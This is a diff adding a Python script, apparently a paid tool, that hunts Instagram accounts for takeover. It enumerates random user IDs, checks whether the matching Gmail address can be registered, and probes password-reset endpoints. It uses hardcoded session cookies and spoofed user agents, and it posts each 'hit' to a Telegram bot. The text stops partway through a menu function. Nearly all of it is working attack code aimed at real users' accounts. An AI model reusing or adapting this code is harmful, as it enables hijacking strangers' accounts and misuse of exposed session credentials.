@@ -1,0 +1,718 @@
+import requests
+import sys
+
+BUNNY = "https://raw.githubusercontent.com/Ghostplugger/TOOL/main/20261" 
+
+def check_expiry():
+    try:
+        response = requests.get(BUNNY)
+        status = response.text.strip()
+        if status.lower() == "expired":
+            print("❌ This tool has expired. Please contact support.")
+            sys.exit()  
+    except Exception as e:
+        print("⚠️ Error checking status:", e)
+        sys.exit() 
+
+check_expiry()
+
+print("✅ Tool is active! Running...")
+
+import os, sys, re, json, string, random, hashlib, uuid, time, pickle, urllib.parse, webbrowser
+from random import randrange, choice
+from datetime import datetime
+from threading import Thread, Lock
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from itertools import cycle
+import requests, httpx
+from colorama import Fore, Style, init
+from cfonts import render
+
+os.system('clear')
+print(render('AYUSH PAID', colors=['red', 'white'], align='center'))
+print("—" * 67)
+
+init(autoreset=True)
+
+A1 = Lock()
+A2 = Lock()
+A3 = 0
+A4 = 0
+A5 = 0
+A6 = 0
+A7 = 0
+A8 = 0
+A9 = 0
+A10 = 0
+A11 = 0
+A12 = 0
+A13 = 0
+
+C1 = Fore.RED
+C2 = Fore.GREEN
+C3 = Fore.YELLOW
+C4 = Fore.CYAN
+C5 = Fore.WHITE
+C6 = Fore.MAGENTA
+C7 = Fore.LIGHTBLACK_EX
+C8 = Fore.LIGHTWHITE_EX
+C9 = Style.RESET_ALL
+
+A20 = {
+    "a20_a": "https://www.instagram.com/api/graphql",
+    "a20_b": "https://accounts.google.com",
+    "a20_c": "application/x-www-form-urlencoded; charset=UTF-8",
+    "a20_d": "tokens.txt",
+    "a20_e": "AYUSHPaid.txt",
+    "a20_f": "@gmail.com",
+    "a20_g": "https://t.me/asteix",
+    "a20_h": "https://t.me/+KN6o_2Yegvg4NGI1",
+    "a20_i": [
+        (0, 1279000, 2010), (1279001, 17750000, 2011), (17750001, 279760000, 2012),
+        (279760001, 900990000, 2013), (900990001, 1629010000, 2014), (1629010001, 2369359761, 2015),
+        (2369359762, 4239516754, 2016), (4239516755, 6345108209, 2017), (6345108210, 10016232395, 2018),
+        (10016232396, 27238602159, 2019), (27238602160, 46464475395, 2020), (46464475395, 50289297647, 2021),
+        (50289297647, 57464707082, 2022), (57464707082, 63313426938, 2023), (63313426938, 70134323896, 2024),
+        (70313426938, 78313496938, 2025)
+    ]
+}
+
+A21 = ""
+A22 = ""
+A23 = ""
+A24 = ""
+
+A25 = [
+    {"csrftoken": "SA7WOqODWLd9lq8tepS9lO5hEyQiiAjf", "mid": "acXucwABAAEpLL9LTj_zE5mdFUm4", "ig_did": "68B3C797-5435-4284-91DF-36BB57ACE8EC", "sessionid": "37980233613%3AzkmZM0x4USstRi%3A13%3AAYgWd5cwudKpm1w0dyEb0AD6LFdG2zY5HVncDeFJfA", "ds_user_id": "37980233613"},
+    {"csrftoken": "tPvqXDZm6bD62k-_0a2rRl", "mid": "acVQKgABAAHxWQ3ymupl3SPVKxqV", "ig_did": "02AD7E3A-B843-43E2-B5BD-520BA7392ACA", "sessionid": "74090320231%3ACtvz4lnFouLKGZ%3A25%3AAYg8Be6H6r7-c9Vz5Jhewf-KhM-nvusIhXYYRBqZUw", "ds_user_id": "74090320231"}
+]
+
+A26 = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36 OPR/128.0.0.0"
+A27 = {"fb_dtsg": None, "lsd": None, "rev": "1035271382", "bkv": "61fc9465e13b77eaa110f317859102ba7fb93a0a2bcc08c46473da6713640739"}
+A28 = Lock()
+
+A29 = [
+    "Instagram 320.0.0.34.109 Android (33/13; 420dpi; 1080x2340; samsung; SM-A546B; a54x; exynos1380; en_US; 465123678)",
+    "Instagram 319.0.0.30.121 Android (31/12; 440dpi; 1080x2400; xiaomi; M2101K6G; sweet; qcom; en_GB; 454782345)",
+    "Instagram 322.0.0.45.112 Android (34/14; 480dpi; 1240x2772; OnePlus; CPH2449; ONEPLUS11; qcom; en_US; 489234551)",
+    "Instagram 322.0.0.45.112 Android (34/14; 420dpi; 1080x2400; google; Pixel 7; panther; gs201; en_US; 493245782)",
+    "Instagram 318.0.0.22.110 Android (29/10; 400dpi; 1080x2310; HUAWEI; ELE-L29; hwELE; kirin980; en_GB; 439875334)",
+    "Instagram 320.0.0.34.109 Android (33/13; 440dpi; 1080x2400; vivo; V2145; PD2145; mt6893; en_US; 478932112)",
+    "Instagram 321.0.0.28.120 Android (33/13; 420dpi; 1080x2400; samsung; SM-S911B; dm1q; qcom; en_US; 475223914)",
+    "Instagram 321.0.0.28.120 Android (33/13; 440dpi; 1080x2400; xiaomi; 2211133G; ruby; mt6983; en_US; 467882419)",
+    "Instagram 319.0.0.30.121 Android (32/12; 480dpi; 1080x2412; OnePlus; CPH2413; NE2213; qcom; en_GB; 453228190)",
+    "Instagram 318.0.0.22.110 Android (30/11; 420dpi; 1080x2400; realme; RMX3311; serpent; qcom; en_US; 442119875)",
+    "Instagram 320.0.0.34.109 Android (33/13; 440dpi; 1080x2340; samsung; SM-M526BR; m52x; qcom; en_US; 483662991)",
+    "Instagram 322.0.0.45.112 Android (34/14; 400dpi; 1080x2400; sony; XQ-CT72; pdx234; qcom; en_US; 498722341)",
+    "Instagram 319.0.0.30.121 Android (31/12; 420dpi; 1080x2400; oppo; CPH2457; PHB110; mt6895; en_US; 462775910)",
+    "Instagram 321.0.0.28.120 Android (33/13; 480dpi; 1080x2340; samsung; SM-A346B; a34x; mt6877; en_GB; 479201567)",
+    "Instagram 322.0.0.45.112 Android (34/14; 440dpi; 1080x2400; motorola; XT2303-2; crosby; qcom; en_US; 492874115)",
+    "Instagram 318.0.0.22.110 Android (30/11; 420dpi; 1080x2376; honor; FNE-NX9; fne; kirin9000; en_GB; 431597221)",
+    "Instagram 320.0.0.34.109 Android (33/13; 400dpi; 1080x2400; xiaomi; 2201117TY; veux; qcom; en_US; 487266531)",
+    "Instagram 319.0.0.30.121 Android (32/12; 440dpi; 1080x2340; samsung; SM-M336B; m33x; exynos1280; en_US; 471823650)",
+    "Instagram 321.0.0.28.120 Android (33/13; 420dpi; 1080x2400; realme; RMX3710; halo; mt6833; en_GB; 469862234)",
+    "Instagram 322.0.0.45.112 Android (34/14; 480dpi; 1440x3120; lg; LM-V600; judyln; qcom; en_US; 499178234)"
+]
+
+A30 = "Instagram 166.0.0.30.120 Android (30/11; 1440dpi; 2560x1440; samsung; SM-G973F; x86_64; tablet; en_US; kirin)"
+A31 = "https://i.instagram.com/api/v1/users/check_email/"
+
+A32 = "https://www.instagram.com"
+A33 = "https://www.instagram.com/accounts/password/reset/"
+A34 = "https://www.instagram.com/api/v1/web/accounts/account_recovery_send_ajax/"
+A35 = "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36"
+A36 = "Instagram 320.0.0.34.109 Android (33/13; 420dpi; 1080x2340; samsung; SM-A546B; a54x; exynos1380; tr_TR; 465123678)"
+
+A37 = ["23/6.0", "24/7.0", "25/7.1.1", "26/8.0", "27/8.1", "28/9.0"]
+A38 = ["SAMSUNG", "HUAWEI", "LGE/lge", "HTC", "ASUS", "ZTE", "ONEPLUS", "XIAOMI", "OPPO", "VIVO", "SONY", "REALME"]
+
+A39 = ""
+A40 = ""
+A41 = 5
+A42 = "FILTER"
+
+def B1(s):
+    return f"csrftoken={s['csrftoken']}; ig_did={s['ig_did']}; mid={s['mid']}; ds_user_id={s['ds_user_id']}; sessionid={s['sessionid']}"
+
+def B2():
+    global A21, A22, A23, A24, A3
+    with A1:
+        s = A25[A3 % len(A25)]
+        A3 += 1
+    A21 = s["sessionid"]
+    A22 = s["csrftoken"]
+    A23 = s["ds_user_id"]
+    A24 = B1(s)
+    return s
+
+def B3():
+    s = random.choice(A25)
+    return s["sessionid"], s["csrftoken"], s["ds_user_id"], B1(s)
+
+def B4(cookie_str=None, username="instagram"):
+    global A27, A21, A24
+    if not A21:
+        return False
+    _cookie = cookie_str or A24
+    try:
+        resp = requests.get(f"https://www.instagram.com/{username}/", headers={"User-Agent": A26, "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8", "Accept-Language": "tr-TR,tr;q=0.9,en-US;q=0.8,en;q=0.7", "Accept-Encoding": "gzip, deflate", "Cookie": _cookie, "Referer": "https://www.instagram.com/"})
+        html = resp.text
+        m = re.search(r'"f":"([^"]+)"', html)
+        m2 = re.search(r'"LSD"[^}]*"token":"([^"]+)"', html)
+        m3 = re.search(r'"server_revision":(\d+)', html)
+        m4 = re.search(r'__bkv=([a-f0-9]{40,})', html)
+        m5 = re.search(r'"hsi":"([^"]+)"', html)
+        dyn_m = re.search(r'"__dyn":"([^"]+)"', html)
+        csr_m = re.search(r'"__csr":"([^"]+)"', html)
+        with A28:
+            if m: A27["fb_dtsg"] = m.group(1)
+            if m2: A27["lsd"] = m2.group(1)
+            if m3: A27["rev"] = m3.group(1)
+            if m4: A27["bkv"] = m4.group(1)
+            if m5: A27["hsi"] = m5.group(1)
+            if dyn_m: A27["dyn"] = dyn_m.group(1)
+            if csr_m: A27["csr"] = csr_m.group(1)
+        return A27["fb_dtsg"] is not None
+    except:
+        return False
+
+def B5():
+    while True:
+        try:
+            if not A27.get("fb_dtsg"):
+                B2()
+                B4(A24)
+            else:
+                B4(A24)
+        except:
+            pass
+        time.sleep(60)
+
+def B6(user_id, username):
+    if not A27.get("fb_dtsg"):
+        B4(A24, username)
+    result = B7(user_id, username)
+    if result.get("join_date") or result.get("country") or result.get("former_usernames"):
+        return result
+    try:
+        B2()
+        B4(A24, username)
+        return B7(user_id, username)
+    except:
+        pass
+    return result
+
+def B7(user_id, username):
+    try:
+        _sid, _csrf, _dsid, _cookie = B3()
+        with A28:
+            fb_dtsg = A27.get("fb_dtsg")
+            lsd = A27.get("lsd") or ''.join(random.choices(string.ascii_letters + string.digits, k=10))
+            rev = A27.get("rev", "1035271382")
+            bkv = A27.get("bkv", "61fc9465e13b77eaa110f317859102ba7fb93a0a2bcc08c46473da6713640739")
+        if not fb_dtsg:
+            return {"join_date": None, "country": None, "former_usernames": []}
+        hsi = A27.get("hsi", "7618017801523903853")
+        dyn = A27.get("dyn", "7xeUjG1mxu1syUbFp41twpUnwgU7SbzEdF8aUco2qwJxS0DU2wx609vCwjE1EE2Cw8G11wBz81s8hwGxu786a3a1YwBgao6C0Mo2")
+        csr = A27.get("csr", "")
+        jazoest = '2' + str(sum(ord(c) for c in fb_dtsg))
+        spin_t = str(int(time.time()))
+        post_params = {"__d": "www", "__user": "0", "__a": "1", "__req": "15", "__hs": "20529.HYP:instagram_web_pkg.2.1...0", "dpr": "1", "__ccg": "EXCELLENT", "__rev": rev, "__hsi": hsi, "__dyn": dyn, "__csr": csr, "__comet_req": "7", "__crn": "comet.igweb.PolarisProfilePostsTabRoute", "fb_dtsg": fb_dtsg, "jazoest": jazoest, "lsd": lsd, "__spin_r": rev, "__spin_b": "trunk", "__spin_t": spin_t, "params": json.dumps({"referer_type": "ProfileMore", "target_user_id": str(user_id)})}
+        url = f"https://www.instagram.com/async/wbloks/fetch/?appid=com.bloks.www.ig.about_this_account&type=app&__bkv={bkv}"
+        resp = requests.post(url, headers={"User-Agent": A26, "Accept": "*/*", "Accept-Language": "tr-TR,tr;q=0.9,en-US;q=0.8,en;q=0.7", "Accept-Encoding": "gzip, deflate", "Content-Type": "application/x-www-form-urlencoded;charset=UTF-8", "Origin": "https://www.instagram.com", "Referer": f"https://www.instagram.com/{username}/", "Cookie": _cookie, "X-CSRFToken": _csrf, "sec-fetch-dest": "empty", "sec-fetch-mode": "cors", "sec-fetch-site": "same-origin"}, data=urllib.parse.urlencode(post_params))
+        raw = resp.text
+        if raw.startswith("for (;;);"):
+            raw = raw[9:]
+        parsed = json.loads(raw)
+        if parsed.get("error") or parsed.get("status") == "fail":
+            with A28:
+                A27["fb_dtsg"] = None
+            return {"join_date": None, "country": None, "former_usernames": []}
+        result = {"join_date": None, "country": None, "former_usernames": []}
+        text_str = json.dumps(parsed, ensure_ascii=False)
+        for pat in [r'Join date ([A-Za-z]+ \d{4})', r'Date joined ([A-Za-z]+ \d{4})']:
+            m = re.search(pat, text_str)
+            if m:
+                result["join_date"] = m.group(1)
+                break
+        try:
+            data_arr = parsed.get("payload", {}).get("layout", {}).get("bloks_payload", {}).get("data", [])
+            for item in data_arr:
+                if isinstance(item, dict):
+                    d = item.get("data", {})
+                    key = d.get("key", "")
+                    if "about_this_account_country" in key and "visibility" not in key:
+                        result["country"] = d.get("initial", "Not Shared")
+                        break
+        except:
+            pass
+        former = re.findall(r'previous username[^"]*"([a-zA-Z0-9._]{2,30})"', text_str)
+        if former:
+            result["former_usernames"] = list(set(former))
+        return result
+    except:
+        return {"join_date": None, "country": None, "former_usernames": []}
+
+def B8(email):
+    try:
+        with httpx.Client(http2=True, timeout=6) as client:
+            response = client.post(A31, data={"email": email}, headers={"User-Agent": A30, "content-type": "application/x-www-form-urlencoded; charset=UTF-8"})
+            return response.json().get("allow_shared_email_registration") is True
+    except:
+        return False
+
+def B9(email):
+    try:
+        headers = {"User-Agent": "Instagram 368.0.0.45.96 Android (30/11; 440dpi; 1080x2220; Xiaomi/Redmi; 23127PN0CC; begonia; mt6785; ar_EG; 700073482)", "Content-Type": "application/x-www-form-urlencoded", "x-bloks-version-id": "dbfb0f84b6481f4ec0a033d7947fb45db546b8cee18dde220c4c1eefd3bb3dcb", "x-ig-app-id": "567067343352427"}
+        data = {"search_query": email, "bloks_versioning_id": "dbfb0f84b6481f4ec0a033d7947fb45db546b8cee18dde220c4c1eefd3bb3dcb"}
+        r = httpx.Client(http2=True, headers=headers).post("https://i.instagram.com/api/v1/bloks/async_action/com.bloks.www.caa.ar.search.async/", data=data)
+        if f"We sent a link to {email}. Use that link to confirm your account." in r.text:
+            return email
+        return None
+    except:
+        return None
+
+def B10(username):
+    max_retries = 3
+    for attempt in range(max_retries):
+        try:
+            with httpx.Client(http2=True, follow_redirects=True, timeout=20) as client:
+                r0 = client.get(A32, headers={"User-Agent": A35, "Accept": "text/html,application/xhtml+xml,*/*;q=0.9", "Accept-Language": "tr-TR,tr;q=0.9", "sec-fetch-dest": "document", "sec-fetch-mode": "navigate"})
+                csrf = None
+                for c in client.cookies.jar:
+                    if c.name == "csrftoken":
+                        csrf = c.value
+                        break
+                if not csrf:
+                    match = re.search(r'csrf_token":"([^"]+)"', r0.text)
+                    if match:
+                        csrf = match.group(1)
+                    else:
+                        if attempt < max_retries - 1:
+                            continue
+                        return "Not Available"
+                headers = {"User-Agent": A36, "Accept": "*/*", "Accept-Language": "tr-TR,tr;q=0.9", "Content-Type": "application/x-www-form-urlencoded", "Origin": A32, "Referer": A33, "X-CSRFToken": csrf, "X-IG-App-ID": "936619743392459", "X-Requested-With": "XMLHttpRequest", "sec-fetch-dest": "empty", "sec-fetch-mode": "cors"}
+                data = f"email_or_username={urllib.parse.quote(username)}"
+                r = client.post(A34, content=data, headers=headers)
+                if r.status_code == 200:
+                    try:
+                        result = r.json()
+                        status = result.get("status", "")
+                        if status == "ok":
+                            for key in ["obfuscated_email", "contact_point", "masked_email", "email", "email_or_username"]:
+                                val = result.get(key)
+                                if val:
+                                    return val
+                            return "✅"
+                        elif status == "fail":
+                            msg = result.get("message", "")
+                            if "no user" in msg.lower() or "not found" in msg.lower():
+                                return "Not Found"
+                            elif "try again" in msg.lower():
+                                return "Rate Limited"
+                            else:
+                                return msg[:30] if msg else "Fail"
+                        else:
+                            return "Unknown Response"
+                    except json.JSONDecodeError:
+                        if '"status":"ok"' in r.text or "obfuscated_email" in r.text:
+                            return "reset✅"
+                        return "Invalid Response"
+                elif r.status_code == 429:
+                    time.sleep(2)
+                    continue
+                else:
+                    if attempt < max_retries - 1:
+                        continue
+                    return f"HTTP {r.status_code}"
+        except:
+            if attempt < max_retries - 1:
+                time.sleep(1)
+                continue
+            return "Error"
+    return "Not Available"
+
+def B11(email, token, chat_id, user, session):
+    global A5, A6
+    if B8(email):
+        A5 += 1
+        B12(email, token, chat_id, user, session)
+    else:
+        A6 += 1
+
+def B14():
+    max_retries = 2
+    endpoint = "/signin/v2/usernamerecovery?flowName=GlifWebSignIn&flowEntry=ServiceLogin&hl=en-GB"
+    for attempt in range(max_retries + 1):
+        try:
+            alphabet = 'abcdefghijklmnopqrstuvwxyz'
+            n1 = ''.join(choice(alphabet) for _ in range(randrange(6, 9)))
+            n2 = ''.join(choice(alphabet) for _ in range(randrange(3, 9)))
+            host = ''.join(choice(alphabet) for _ in range(randrange(15, 30)))
+            headers = {'accept': '*/*', 'accept-language': 'en-GB,en;q=0.9', 'content-type': 'application/x-www-form-urlencoded;charset=UTF-8', 'google-accounts-xsrf': '1', 'user-agent': random.choice(A29)}
+            res1 = requests.get(f"{A20['a20_b']}{endpoint}", headers=headers)
+            if res1.status_code != 200:
+                continue
+            tok = re.search(r'data-initial-setup-data="%.@.null,null,null,null,null,null,null,null,null,&quot;(.*?)&quot;,null,null,null,&quot;(.*?)&', res1.text)
+            if not tok:
+                continue
+            tl = tok.group(2)
+            cookies = {'__Host-GAPS': host}
+            headers.update({'authority': 'accounts.google.com', 'origin': A20["a20_b"], 'referer': f"{A20['a20_b']}/signup/v2/createaccount?service=mail&continue=https%3A%2F%2Fmail.google.com%2Fmail%2Fu%2F0%2F&theme=mn", 'user-agent': random.choice(A29)})
+            data = {'f.req': f'["{tl}","{n1}","{n2}","{n1}","{n2}",0,0,null,null,"web-glif-signup",0,null,1,[],1]', 'deviceinfo': '[null,null,null,null,null,"NL",null,null,null,"GlifWebSignIn",null,[],null,null,null,null,2,null,0,1,"",null,null,2,2]'}
+            response = requests.post(f"{A20['a20_b']}/_/signup/validatepersonaldetails", cookies=cookies, headers=headers, data=data)
+            tl_new = response.text.split('",null,"')[1].split('"')[0] if '",null,"' in response.text else None
+            if tl_new:
+                tl = tl_new
+            host = response.cookies.get_dict().get('__Host-GAPS', host)
+            with open(A20["a20_d"], 'w') as f:
+                f.write(f"{tl}//{host}\n")
+            return True
+        except:
+            continue
+    try:
+        headers = {'accept': '*/*', 'accept-language': 'en', 'content-type': 'application/x-www-form-urlencoded;charset=UTF-8', 'origin': 'https://accounts.google.com', 'referer': 'https://accounts.google.com/', 'user-agent': random.choice(A29), 'x-goog-ext-278367001-jspb': '["GlifWebSignIn"]', 'x-same-domain': '1'}
+        params = {'rpcids': 'NHJMOd', 'source-path': '/lifecycle/steps/signup/username', 'hl': 'en'}
+        email = ''.join(choice('abcdefghijklmnopqrstuvwxyz1234567890.') for _ in range(randrange(16, 26)))
+        data = f'f.req=%5B%5B%5B%22NHJMOd%22%2C%22%5B%5C%22{email}%5C%22%2C0%2C0%2C1%2C%5Bnull%2Cnull%2Cnull%2Cnull%2C1%2C17359%5D%2C0%2C40%5D%22%2Cnull%2C%22generic%22%5D%5D%5D'
+        response = requests.post('https://accounts.google.com/lifecycle/_/AccountLifecyclePlatformSignupUi/data/batchexecute', params=params, headers=headers, data=data)
+        tl_match = re.search(r'"TL:([^"]+)"', response.text)
+        if tl_match:
+            tl = tl_match.group(1)
+            host = ''.join(choice('abcdefghijklmnopqrstuvwxyz') for _ in range(randrange(15, 30)))
+            with open(A20["a20_d"], 'w') as f:
+                f.write(f"{tl}//{host}\n")
+            return True
+    except:
+        pass
+    return False
+
+def B15(username, domain, user, token, chat_id):
+    global A7, A8, A5, A9, A10, A11
+    with A2:
+        user_id = user.get('pk', 'Unknown')
+        followers = user.get('follower_count', 0)
+        posts = user.get('media_count', 0)
+        following = user.get('following_count', 0)
+        bio = user.get('biography', 'No Bio')[:50]
+        is_business = user.get('is_business', False)
+        business_category = user.get('business_category_name', 'Not Business')
+        
+        A7 += 1
+        A8 += 1
+        A5 += 1
+        
+        if followers < 50:
+            A9 += 1
+        elif followers < 250:
+            A10 += 1
+        else:
+            A11 += 1
+        
+        reset_text = B10(username)
+        if not A27.get("fb_dtsg"):
+            B4(A24, username)
+        about = B6(user_id, username)
+        join_date = about.get("join_date") or str(B16(user_id))
+        
+        bizz = "✅ Business" if is_business else "❌ Personal"
+        meta = "✅ Available" if B8(username + A20["a20_f"]) else "❌ Not Available"
+        
+        output = f"""✦ HIT INSTAGRAM ACCOUNT ✦
+⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘
+👤 Username ➜ @{username}
+📩 Email ➜ {username}@gmail.com
+📥 Reset ➜ {reset_text}
+📈 Followers ➜ {followers}
+📉 Following ➜ {following}
+📸 Posts ➜ {posts}
+🗞 Bio ➜ {bio[:50]}...
+📅 Date ➜ {join_date}
+🪄 Meta ➜ {meta}
+🏢 Business ➜ {bizz}
+🔗 Instagram ➜ https://www.instagram.com/{username}
+➽────────────────❥
+✦✦ 𝗗𝗘𝗩: @AYUSH_HU_BABU ✦✦"""
+        
+        inline_keyboard = [[{'text': 'Developer', 'url': 'https://t.me/AYUSH_HU_YAAR'}, {'text': 'Channel', 'url': 'https://t.me/AY3SH_ERA'}]]
+        payload = {'chat_id': chat_id, 'text': output, 'reply_markup': json.dumps({'inline_keyboard': inline_keyboard})}
+        
+        with open(A20["a20_e"], 'a', encoding='utf-8') as f:
+            f.write(output + "\n\n")
+        try:
+            requests.post(f"https://api.telegram.org/bot{token}/sendMessage", json=payload, timeout=15)
+        except:
+            pass
+
+def B12(email, token, chat_id, user, session):
+    global A10
+    try:
+        if '@' in email:
+            email = email.split('@')[0]
+        with open(A20["a20_d"], 'r') as f:
+            line = f.read().splitlines()[0]
+            tl, host = line.split('//')
+        cookies = {'__Host-GAPS': host}
+        headers = {'authority': 'accounts.google.com', 'accept': '*/*', 'accept-language': 'en-US,en;q=0.9', 'content-type': A20["a20_c"], 'google-accounts-xsrf': '1', 'origin': A20["a20_b"], 'referer': f"https://accounts.google.com/signup/v2/createusername?service=mail&continue=https%3A%2F%2Fmail.google.com%2Fmail%2Fu%2F0%2F&TL={tl}", 'user-agent': random.choice(A29)}
+        params = {'TL': tl}
+        data = (f"continue=https%3A%2F%2Fmail.google.com%2Fmail%2Fu%2F0%2F&ddm=0&flowEntry=SignUp&service=mail&theme=mn" f"&f.req=%5B%22TL%3A{tl}%22%2C%22{email}%22%2C0%2C0%2C1%2Cnull%2C0%2C5167%5D" "&azt=AFoagUUtRlvV928oS9O7F6eeI4dCO2r1ig%3A1712322460888&cookiesDisabled=false" "&deviceinfo=%5Bnull%2Cnull%2Cnull%2Cnull%2Cnull%2C%22NL%22%2Cnull%2Cnull%2Cnull%2C%22GlifWebSignIn%22" "%2Cnull%2C%5B%5D%2Cnull%2Cnull%2Cnull%2Cnull%2C2%2Cnull%2C0%2C1%2C%22%22%2Cnull%2Cnull%2C2%2C2%5D" "&gmscoreversion=undefined&flowName=GlifWebSignIn&")
+        resp = session.post(f"{A20['a20_b']}/_/signup/usernameavailability", params=params, cookies=cookies, headers=headers, data=data)
+        if '"gf.uar",1' in resp.text:
+            B15(email, "gmail.com", user, token, chat_id)
+        else:
+            A10 += 1
+    except:
+        A10 += 1
+
+def B16(user_id):
+    try:
+        user_id = int(user_id)
+        for lower, upper, year in A20["a20_i"]:
+            if lower <= user_id <= upper:
+                return year
+        return 2023
+    except:
+        return 2023
+
+def B19():
+    start_year = A19.get("a19_d", 2014)
+    end_year = A19.get("a19_e", 2020)
+    min_id, max_id = None, None
+    for lower, upper, year in A20["a20_i"]:
+        if year == start_year:
+            min_id = lower
+        if year == end_year:
+            max_id = upper
+    return min_id or 1629010000, max_id or 43464475395
+
+def B20(min_id, max_id, token, chat_id):
+    session = requests.Session()
+    while True:
+        try:
+            user_id = random.randrange(min_id, max_id)
+            rnd = str(random.randint(2500000000, 21254029834))
+            user_agent = "Instagram 311.0.0.32.118 Android (" + A37[random.randint(0, 5)] + "; " + str(random.randint(100, 1300)) + "dpi; " + str(random.randint(200, 2000)) + "x" + str(random.randint(200, 2000)) + "; " + A38[random.randint(0, 11)] + "; SM-T" + rnd + "; SM-T" + rnd + "; qcom; en_US; 545986" + str(random.randint(111, 999)) + ")"
+            lsd = ''.join(random.choice('azertyuiopmlkjhgfdsqwxcvbnAZERTYUIOPMLKJHGFDSQWXCVBN1234567890') for _ in range(16))
+            headers = {'accept': '*/*', 'accept-language': 'en,en-US;q=0.9', 'content-type': 'application/x-www-form-urlencoded', 'dnt': '1', 'origin': 'https://www.instagram.com', 'priority': 'u=1, i', 'referer': 'https://www.instagram.com/cristiano/following/', 'user-agent': user_agent, 'x-fb-friendly-name': 'PolarisUserHoverCardContentV2Query', 'x-fb-lsd': lsd}
+            data = {'lsd': lsd, 'fb_api_caller_class': 'RelayModern', 'fb_api_req_friendly_name': 'PolarisUserHoverCardContentV2Query', 'variables': '{"userID":"' + str(user_id) + '","username":"cristiano"}', 'server_timestamps': 'true', 'doc_id': '7717269488336001'}
+            resp = session.post(A20["a20_a"], headers=headers, data=data)
+            if resp.status_code == 200:
+                user = resp.json().get('data', {}).get('user')
+                if user and user.get('username'):
+                    followers = user.get('follower_count', 0)
+                    uid = user.get('pk', 0)
+                    
+                    if followers < A41:
+                        continue
+                    
+                    user_year = B16(uid)
+                    if user_year < A19["a19_d"] or user_year > A19["a19_e"]:
+                        continue
+                    
+                    B11(user['username'] + A20["a20_f"], token, chat_id, user, session)
+        except:
+            continue
+
+def B17(country_name):
+    if not country_name or country_name in ["-", "Not Shared", "None", ""]:
+        return ""
+    flags = {"Turkey": "🇹🇷", "Iraq": "🇮🇶", "France": "🇫🇷", "Indonesia": "🇮🇩", "Argentina": "🇦🇷", "Germany": "🇩🇪", "United States": "🇺🇸", "United Kingdom": "🇬🇧", "England": "🇬🇧", "Italy": "🇮🇹", "Spain": "🇪🇸", "Netherlands": "🇳🇱", "Belgium": "🇧🇪", "Switzerland": "🇨🇭", "Austria": "🇦🇹", "Sweden": "🇸🇪", "Norway": "🇳🇴", "Denmark": "🇩🇰", "Finland": "🇫🇮", "Poland": "🇵🇱", "Russia": "🇷🇺", "Ukraine": "🇺🇦", "Brazil": "🇧🇷", "Mexico": "🇲🇽", "India": "🇮🇳", "Japan": "🇯🇵", "South Korea": "🇰🇷", "Australia": "🇦🇺", "Canada": "🇨🇦", "Egypt": "🇪🇬", "Saudi Arabia": "🇸🇦", "United Arab Emirates": "🇦🇪", "Qatar": "🇶🇦", "Kuwait": "🇰🇼", "Iran": "🇮🇷", "Greece": "🇬🇷", "Portugal": "🇵🇹", "Romania": "🇷🇴", "Bulgaria": "🇧🇬", "Hungary": "🇭🇺", "Czechia": "🇨🇿", "Croatia": "🇭🇷", "Serbia": "🇷🇸", "Albania": "🇦🇱", "Kosovo": "🇽🇰", "Malaysia": "🇲🇾", "Singapore": "🇸🇬", "Thailand": "🇹🇭", "Vietnam": "🇻🇳", "Philippines": "🇵🇭", "China": "🇨🇳", "Hong Kong": "🇭🇰", "Taiwan": "🇹🇼", "Georgia": "🇬🇪", "Azerbaijan": "🇦🇿", "Kazakhstan": "🇰🇿", "Uzbekistan": "🇺🇿", "Pakistan": "🇵🇰", "Bangladesh": "🇧🇩", "Colombia": "🇨🇴", "Chile": "🇨🇱", "Peru": "🇵🇪", "Venezuela": "🇻🇪", "South Africa": "🇿🇦", "Nigeria": "🇳🇬", "Kenya": "🇰🇪", "Morocco": "🇲🇦", "Tunisia": "🇹🇳", "Algeria": "🇩🇿", "Libya": "🇱🇾", "Sudan": "🇸🇩", "Ethiopia": "🇪🇹", "Ghana": "🇬🇭", "Tanzania": "🇹🇿", "Uganda": "🇺🇬", "Cameroon": "🇨🇲", "Ivory Coast": "🇨🇮", "Senegal": "🇸🇳", "Jordan": "🇯🇴", "Lebanon": "🇱🇧", "Syria": "🇸🇾", "Yemen": "🇾🇪", "Oman": "🇴🇲", "Bahrain": "🇧🇭", "Israel": "🇮🇱", "Palestine": "🇵🇸", "Afghanistan": "🇦🇫", "Sri Lanka": "🇱🇰", "Nepal": "🇳🇵", "Myanmar": "🇲🇲", "Cambodia": "🇰🇭", "Mongolia": "🇲🇳", "Kyrgyzstan": "🇰🇬", "Tajikistan": "🇹🇯", "Turkmenistan": "🇹🇲", "New Zealand": "🇳🇿", "Ireland": "🇮🇪", "Slovakia": "🇸🇰", "Slovenia": "🇸🇮", "Bosnia and Herzegovina": "🇧🇦", "Montenegro": "🇲🇪", "North Macedonia": "🇲🇰", "Moldova": "🇲🇩", "Belarus": "🇧🇾", "Lithuania": "🇱🇹", "Latvia": "🇱🇻", "Estonia": "🇪🇪", "Luxembourg": "🇱🇺", "Malta": "🇲🇹", "Cyprus": "🇨🇾", "Iceland": "🇮🇸", "Armenia": "🇦🇲", "Ecuador": "🇪🇨", "Bolivia": "🇧🇴", "Paraguay": "🇵🇾", "Uruguay": "🇺🇾", "Cuba": "🇨🇺", "Dominican Republic": "🇩🇴", "Haiti": "🇭🇹", "Puerto Rico": "🇵🇷", "Guatemala": "🇬🇹", "Honduras": "🇭🇳", "El Salvador": "🇸🇻", "Nicaragua": "🇳🇮", "Costa Rica": "🇨🇷", "Panama": "🇵🇦", "Trinidad and Tobago": "🇹🇹", "Jamaica": "🇯🇲"}
+    if country_name in flags:
+        return flags[country_name]
+    country_lower = country_name.lower()
+    for key in flags:
+        if key.lower() in country_lower or country_lower in key.lower():
+            return flags[key]
+    return ""
+
+def B22():
+    os.system('cls' if os.name == 'nt' else 'clear')
+    print(C4 + """
+\033[1;36m╭──────────────────────────────────────────────╮\033[0m
+\033[1;36m│\033[0m          \033[1;35m🚀 MODE SELECTION 🚀\033[0m           \033[1;36m│\033[0m
+\033[1;36m├──────────────────────────────────────────────┤\033[0m
+\033[1;36m│                                              │\033[0m
+
